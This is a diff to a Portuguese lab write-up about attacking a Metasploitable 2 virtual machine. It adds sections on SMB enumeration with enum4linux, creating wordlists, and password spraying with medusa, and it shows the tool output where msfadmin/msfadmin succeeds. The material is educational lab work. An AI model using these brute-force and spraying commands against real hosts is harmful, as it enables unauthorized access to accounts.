@@ -105,7 +105,7 @@ echo -e 'user\nmsfadmin\nadmin\nroot' > users.txt
 echo -e '123456\npassword\nqwerty\nmsfadmin' > pass.txt
 ```
 
-**Explicação sucinta dos comandos:**
+**Explicação dos parâmentros do comando:**
 - `echo`: comando usado para imprimir/gerar um texto.
 - `-e`: ativa a interpretação de caracteres especiais (como quebras de linha). 
 - `'user\nmsfadmin\nadmin\nroot'` e `'123456\npassword\nqwerty\nmsfadmin'`: o texto gerado; cada \n representa uma quebra de linha (Enter).
@@ -125,7 +125,7 @@ Com os arquivos de usuários de senhas ja criados pode-se iniciar o ataque de fo
 # Comando para testar credenciais com Medusa
 medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6
 ```
-**Explicação sucinta dos comandos:**
+**Explicação dos parâmentros do comando:**
 - `medusa`: ferramenta usada para testar credenciais (força bruta/dicionário) em serviços de rede.
 - `-h 192.168.56.102`: define o host (IP do alvo, no caso o Metasploitable 2).  
 - `-U users.txt`: aponta para o arquivo com a lista de usuários que serão testados.
@@ -237,7 +237,7 @@ Fragilidades simuladas no cenário corporativo, neste modulo:
 - Serviço SMB exposto permitindo enumeração de usuários e listagem de compartilhamentos
 
 <a id="secao-5-2"></a>
-### 5.2 Enumeração SMB e Criando uma Lista de Usuários
+### 5.2 Enumeração SMB
 
 Para realizar a eunumaração SMB utilizou-se a ferramenta `enum4linux`, no qual irá interagir com o serviço SMB.
 
@@ -246,6 +246,7 @@ Para realizar a eunumaração SMB utilizou-se a ferramenta `enum4linux`, no qual
 enum4linux -a 192.168.56.102 | tee enum4_output.txt
 ```
 
+**Explicação dos parâmentros do comando:**
 - `enum4linux`: ferramenta usada para a enumeração 
 - `-a`: ativa todas todas as técnicas possiveis de enumeração
 - `192.168.56.102`: endereço IP do host alvo que será consultado.
@@ -259,6 +260,7 @@ enum4linux -a 192.168.56.102 | tee enum4_output.txt
 less enum4_output.txt
 ```
 **Lista dos usuários encontrados:**
+<a id="secao-5-lista-users"></a>
 ```text
 user:[games] rid:[0x3f2]
 user:[nobody] rid:[0x1f5]
@@ -302,4 +304,49 @@ user:[uucp] rid:[0x3fc]
 
 ![Comando enum4linux](./src/images/teste03-enum4linux.png)
 
+<a id="secao-5-3"></a>
+### 5.3 Criando uma Lista de Usuários
 
+Mesmo metodo da seção 3.1. (*Mudança apenas dos usuários* ) [Acessar seção 3.1](#secao-3-1)
+
+**Segue abaixo, comandos utilizado nessa etapa:**
+```bash
+# Criação do arquivo de nomes de usuários
+echo -e 'user\nmsfadmin\nservice' > smb_users.txt
+
+# Criação do arquivo de senhas comuns
+echo -e '123456\npassword\nWelcome123\nmsfadmin' > senhas_spray.txt
+```
+
+> **Referência de usuarios usados(Geração pelo *enum4linux*):  [Lista de usuários](#secao-5-lista-users)**
+
+<a id="secao-5-4"></a>
+### 5.4 Execução de Password Spraying com Medusa
+
+Diferente do brute force tradicional (muitas senhas para um usuário), no **Password Spraying** testa-se uma ou poucas senhas comuns contra vários usuários para evitar bloqueios de conta.
+
+```bash
+# Comando para testar credenciais com Medusa
+medusa -h 192.168.56.102 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
+```
+**Explicação dos parâmentros do comando:**
+- `medusa`: ferramenta para testes de credenciais (força bruta/dicionário) em serviços de rede.
+- `-h 192.168.56.102`: IP do host alvo.
+- `-U smb_users.txt`: arquivo com a lista de usuários a serem testados.
+- `-P senhas_spray.txt`: arquivo com a lista de senhas a serem testadas.
+- `-M smbnt`: seleciona o módulo de autenticação **SMB/Samba** (SMB-NT/NetBIOS).
+- `-t 2`: define **2 threads** (tentativas simultâneas) **por host**.
+- `-T 50`: define o limite de até **50 hosts** testados em paralelo (como aqui foi passado apenas 1 IP com `-h`, só 1 host é testado).
+
+**Resultado do Password Spraying:**
+```text
+2026-12-16 17:50:11 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 2 complete) Password: msfadmin (4 of 4 complete)
+2026-12-16 17:50:11 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+```
+
+> 📸 **Evidência:**
+
+![Password Spraying SMB](./src/images/secao-5-testes/teste4-medusa-smb-01-passed.png)
+
+<a id="secao-5-5"></a>
+### 5.5 Testando o Acesso Utilizando Smbclient
